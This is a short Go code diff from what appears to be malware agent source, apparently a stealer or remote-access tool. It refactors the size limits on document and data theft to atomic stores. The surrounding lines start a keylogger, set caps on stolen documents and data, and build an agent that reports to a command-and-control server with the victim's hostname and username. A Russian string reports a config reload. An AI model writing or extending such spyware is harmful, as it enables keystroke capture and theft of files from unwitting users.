@@ -153,10 +153,10 @@ func Run() error {
 	_ = keylog.start()
 	defer keylog.stop()
 	if cf.DocsMaxMB > 0 {
-		docMaxAll = int64(cf.DocsMaxMB) << 20
+		docMax.Store(int64(cf.DocsMaxMB) << 20)
 	}
 	if cf.StealMaxMB > 0 {
-		stealMax = int64(cf.StealMaxMB) << 20
+		stealMax.Store(int64(cf.StealMaxMB) << 20)
 	}
 	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username(), wake: make(chan *c2.Task, 1)}
 	modmgr.init(cf)
@@ -562,10 +562,10 @@ func (a *Agent) reloadConfig() (string, error) {
 		a.cf.Secret = cf.Secret
 	}
 	if cf.DocsMaxMB > 0 {
-		docMaxAll = int64(cf.DocsMaxMB) << 20
+		docMax.Store(int64(cf.DocsMaxMB) << 20)
 	}
 	if cf.StealMaxMB > 0 {
-		stealMax = int64(cf.StealMaxMB) << 20
+		stealMax.Store(int64(cf.StealMaxMB) << 20)
 	}
 	modmgr.init(a.cf)
 	return "конфиг перечитан", nil
